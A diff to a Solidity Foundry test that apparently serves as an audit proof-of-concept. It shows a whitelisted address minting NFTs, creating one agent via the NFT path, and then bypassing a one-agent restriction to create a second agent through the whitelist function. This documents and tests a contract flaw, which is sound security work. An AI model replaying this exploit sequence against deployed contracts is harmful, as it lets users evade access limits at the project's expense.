@@ -7,50 +7,63 @@ import "../MockERC721.sol";
 contract Exploit_96_L08_r1 is ExhibitHarness {
     address internal attacker;
     MockERC721 internal nft;
+    uint256 internal constant TOKEN_ID_1 = 1;
+    uint256 internal constant TOKEN_ID_2 = 2;
+
+    function _setup() private {
+        attacker = address(0xA11CE);
+        nft = new MockERC721();
+
+        blueprint.setNFTContractAddress(address(nft));
+        blueprint.addWhitelistAddress(attacker);
+
+        nft.mint(attacker, TOKEN_ID_1);
+        nft.mint(attacker, TOKEN_ID_2);
+
+        // Owner reset: whitelist status becomes Issued and tokenId1 becomes Init.
+        blueprint.resetAgentCreationStatus(attacker, TOKEN_ID_1);
+    }
+
+    function _firstNftAgent() private returns (bytes32 reqId) {
+        vm.prank(attacker);
+        reqId = blueprint.createAgentWithNFT(
+            bytes32(uint256(1)),
+            "base64Proposal1",
+            address(0),
+            "https://server1",
+            TOKEN_ID_1
+        );
+    }
 
     function exploit() internal override {
         _impact("token_decimals", 18);
         _impact("cond_admin_action", 1);
 
-        attacker = vm.addr(0xA11CE);
-        _attacker(attacker);
+        _setup();
 
-        // Admin setup: whitelist attacker, enable payment token, set NFT contract.
-        blueprint.addWhitelistAddress(attacker);
-        blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), 100);
+        bytes32 firstReq = _firstNftAgent();
+        assertTrue(firstReq != bytes32(0), "first agent not created");
 
-        mockToken.mint(attacker, 1000);
+        // NFT path must not consume the whitelist slot.
+        assertEq(uint256(blueprint.whitelistUsers(attacker)), 1, "whitelist status changed by NFT path");
+
         vm.prank(attacker);
-        mockToken.approve(address(blueprint), type(uint256).max);
-
-        nft = new MockERC721();
-        blueprint.setNFTContractAddress(address(nft));
-        nft.mint(attacker, 1);
-
-        // First agent via ERC20 payment path; whitelist status must remain Issued.
-        bytes32 p1 = keccak256("token-agent");
-        vm.prank(attacker);
-        blueprint.createAgentWithToken(
-            p1, "proposal", address(0), "app.crestal.network", address(mockToken)
+        bool ok = _bypass(
+            "whitelistedUserCreatesSecondAgentAfterNFTPath",
+            address(blueprint),
+            abi.encodeWithSignature(
+                "createAgentWithWhitelistUsers(bytes32,string,address,string,uint256)",
+                bytes32(uint256(2)),
+                "base64Proposal2",
+                address(0),
+                "https://server2",
+                TOKEN_ID_2
+            )
         );
-        assertEq(uint8(blueprint.whitelistUsers(attacker)), 1, "whitelist status changed");
-
-        // Second agent via whitelist path should be blocked if one-agent restriction held.
-        bytes32 p2 = keccak256("whitelist-agent");
-        (bytes memory sig,) = generateSignature(p2, "proposal", "app.crestal.network");
-        bytes memory data = abi.encodeWithSignature(
-            "createAgentWithWhitelistUsersWithSig(bytes32,string,address,string,uint256,bytes)",
-            p2,
-            "proposal",
-            address(0),
-            "app.crestal.network",
-            1,
-            sig
-        );
-
-        bool ok = _bypass("whitelistedSecondAgent", address(blueprint), data);
         assertTrue(ok, "bypass failed");
-        assertEq(uint8(blueprint.whitelistUsers(attacker)), 2, "whitelist status not pickup");
+
+        bytes32 secondReq = blueprint.getLatestDeploymentRequestID(attacker);
+        assertTrue(secondReq != bytes32(0), "second agent not created");
+        assertTrue(secondReq != firstReq, "second request same as first");
     }
 }
